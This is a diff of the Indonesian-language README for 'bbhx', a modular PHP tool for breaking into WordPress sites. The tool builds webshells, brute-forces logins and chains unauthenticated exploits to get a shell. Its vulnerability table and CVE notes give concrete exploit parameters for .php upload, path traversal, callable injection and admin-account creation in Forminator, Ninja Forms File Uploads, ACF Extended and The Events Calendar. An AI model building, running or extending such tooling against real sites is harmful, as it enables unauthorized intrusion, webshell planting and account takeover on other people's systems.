 - Hapus state/cookie lokal: `Remove-Item "$env:TEMP\bbhx_*" -Force`.
 
 ---
 
 ## Edit DB vuln
 
-DB bawaan ada di fungsi `vuln_db()` dalam `bbhx.php` — formatnya array:
+DB bawaan ada di fungsi `vuln_db()` dalam `lib/recon.php` — formatnya array:
 
 ```php
 'core' => [
@@ -509,7 +569,7 @@ DB bawaan ada di fungsi `vuln_db()` dalam `bbhx.php` — formatnya array:
 
 Entri cocok kalau versi terdeteksi `<= max` (`version_compare`). Daftar plugin yang di-probe (selain yang kelihatan di HTML) ada di `probe_plugin_slugs()`; file penanda plugin ada di `probe_plugin_statics()` (statis: readme / changelog / license / release_log) dan `probe_plugin_files()` (file utama `.php`, cuma dihitung kalau code 200).
 
-Isi bawaan **v2.4.0**:
+Isi bawaan **v2.5.0**:
 
 | Target | Versi rentan | CVE | Keterangan |
 |---|---|---|---|
@@ -523,16 +583,33 @@ Isi bawaan **v2.4.0**:
 | `forminator` | ≤ 1.56.1 | CVE-2026-15748 | Forminator custom form: forged Select record → upload `.php` unauth |
 | `ninja-forms-uploads` | ≤ 3.3.26 | CVE-2026-0740 | Ninja Forms File Uploads: POST temp-name (`image_jpg`) dipakai mentah → traversal `.php` (≤ 3.3.24) / `.pht` di tmp (≤ 3.3.26) unauth |
 | `acf-extended` | 0.9.0.5 – 0.9.1.1 | CVE-2025-13486 | `form[render]` callable di `prepare_form()` → `call_user_func_array(wp_insert_user)` = bikin admin unauth (butuh halaman form ACF buat nonce) |
+| `the-events-calendar` | ≤ 6.17.3 | CVE-2026-78006 / 78159 | komentar event → block `wp:legacy-widget` → gadget `Lazy_Post_Collection` (`array_map(callback,ids)`) / callable `classes` map → `wp_update_user` reset admin unauth (butuh halaman event + komentar aktif + V2 template) |
 
 ---
 
 ## Struktur file
 
+Sejak **v2.5.0** koden di-split (sebelumnya monolith `bbhx.php` ~2567 baris):
+
 ```
 bbhx/
-├─ bbhx.php   # seluruh tool (single-file, gak butuh dependency)
-└─ README.md       # dokumentasi ini
+├─ bbhx.php            # entry: globals + require lib/*.php + parse args + dispatch (~166 baris)
+├─ lib/
+│  ├─ core.php         # helper, output berwarna, class Http, state/verify, page helper
+│  ├─ shell.php        # payload webshell + builder zip (plugin/revslider) + editor snippet
+│  ├─ recon.php        # recon WP + vuln_db + vuln_hits + probe plugin/theme/user/uploads
+│  ├─ auth.php         # brute login (xmlrpc multicall / wp-login) + wp_login
+│  ├─ mod-basic.php    # modul unauth: wp-file-manager, wp-symposium, simple-file-list, revslider
+│  ├─ mod-pe.php       # modul unauth: PRO Elements / Elementor Pro (CVE-2026-32475)
+│  ├─ mod-forms.php    # modul unauth: Forminator, Ninja Forms File Uploads, ACF Extended
+│  ├─ mod-tec.php      # modul unauth: The Events Calendar (CVE-2026-78006/78159)
+│  ├─ login.php        # strategi pasca-login: REST media, plugin zip, theme/plugin editor
+│  ├─ acquire.php      # orchestrator acquire_shell()
+│  └─ commands.php     # action CLI: scan/vuln/enum/brute/shell/cmd/exploit/selftest
+└─ README.md           # dokumentasi ini
 ```
+
+Semua function tetap **global** (gak ada namespace/class baru kecuali `Http`); `bbhx.php` me-require semua module berurutan dulu baru main. Tambah modul baru = bikin `lib/mod-<nama>.php` + daftar fungsi di situ + satu baris `require` di `bbhx.php` + entri di `vuln_db()` + blok di `acquire_shell()` + cek di `cmd_selftest()`.
 
 ---
 
@@ -547,3 +624,5 @@ bbhx/
 - CVE-2026-15748 — Forminator ≤ 1.56.1 custom form: forged Select record (`return=1`, `field_type=upload`, `field_array[additional-type]=ph(p)|text/x-php`) → unauth upload `.php` (fixed 1.56.2)
 - CVE-2026-0740 — Ninja Forms File Uploads ≤ 3.3.26: parameter POST `image_jpg` (slug nama file `image.jpg`) dipakai mentah sbg nama file tujuan `move_uploaded_file()` → traversal `.php` (≤ 3.3.24), `.phtml`/`.pht` di `uploads/ninja-forms/tmp/` (3.3.25/3.3.26); fixed 3.3.27; blog Lexfo/Ambionics `blog.lexfo.fr/ninja-forms-uploads_rce.html`, GHSA-v8wq-rjpf-669f
 - CVE-2025-13486 — ACF Extended 0.9.0.5 – 0.9.1.1: `acfe_module_form_front_render::prepare_form()` manggil `call_user_func_array($form['render'], array($form))` dari input `form[render]` di AJAX nopriv `acfe/form/render_form_ajax` → `wp_insert_user` bikin admin; fixed 0.9.2; Wordfence advisory (`wordfence.com/threat-intel/vulnerabilities/wordpress-plugins/acf-extended/...unauthenticated-remote-code-execution-in-prepare-form`), Metasploit `wp_acf_extended_rce.rb` (CERT.PL / Marcin Dudek)
+- CVE-2026-78006 — The Events Calendar ≤ 6.17.4: object injection di `is_safe_widget_instance()` (guard `@unserialize(..., allowed_classes=false)` + `contains_object()` bisa di-bypass pakai ekor invalid; `enable_rendering_widget_copied()` forge `wp_hash` integrity) → gadget `Lazy_Post_Collection::__unserialize()` → `custom_unserialize()` → `array_map(callback, ids)` = RCE; fixed 6.17.4.1; Wordfence Argus (Chloe Chamberland), blog `wordfence.com/blog/2026/09/wordfence-argus-identifies-two-critical-unauthenticated-vulnerability-chains-leading-to-remote-code-execution-in-the-events-calendar-plugin`
+- CVE-2026-78159 — The Events Calendar ≤ 6.17.3: code injection via widget `classes` map — `Element_Classes::parse_array()` manggil value string yang `is_callable()` (gak dibatasi Closure) → `wp_update_user` reset admin; fixed 6.17.3.1; delivery lewat komentar `wp:legacy-widget` + moderation preview (`do_blocks()` atas HTML komentar di template V2 single-event); PoC: `github.com/abraxas/CVE-2026-78159`, GHSA-9c57-9fxg-8x9j
